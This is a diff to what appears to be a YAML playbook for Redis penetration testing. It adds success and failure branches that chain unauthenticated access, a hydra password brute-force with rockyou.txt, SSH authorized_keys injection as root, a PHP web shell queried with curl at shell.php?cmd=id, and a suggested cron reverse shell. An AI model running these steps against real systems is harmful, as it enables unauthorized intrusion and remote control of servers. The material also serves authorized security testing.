@@ -24,6 +24,8 @@ techniques:
       - os:Linux 5.4.0-42-generic x86_64
     commonMistakes:
       - If `NOAUTH Authentication required`, test common passwords from wordlist with `AUTH <password>`.
+    ifSuccess: Unauthenticated Redis access! Proceed to SSH authorized_keys injection or web shell drop.
+    ifFailure: Password required. Try `hydra -P rockyou.txt redis://{{TARGET}}`.
     references:
       - https://book.hacktricks.xyz/network-services-pentesting/6379-pentesting-redis
   - id: redis-ssh-inject
@@ -38,6 +40,8 @@ techniques:
       - OK
     commonMistakes:
       - Target must be running Redis as `root` or target user, and target user must allow SSH passwordless key login.
+    ifSuccess: SSH key written! Log in with `ssh root@{{TARGET}}`.
+    ifFailure: Permission denied on `/root/.ssh/`. Try web directory `/var/www/html/` for PHP webshell drop.
     references:
       - https://book.hacktricks.xyz/network-services-pentesting/6379-pentesting-redis
   - id: redis-webshell-drop
@@ -52,5 +56,7 @@ techniques:
       - OK
     commonMistakes:
       - Webroot might be in custom folder like `/var/www/wordpress/` or `/opt/app/public/`.
+    ifSuccess: 'Web shell written! Execute commands: `curl "{{TARGET_URL}}/shell.php?cmd=id"`.'
+    ifFailure: Permission denied writing to `/var/www/html/`. Try cron job reverse shell.
     references:
       - https://book.hacktricks.xyz/network-services-pentesting/6379-pentesting-redis
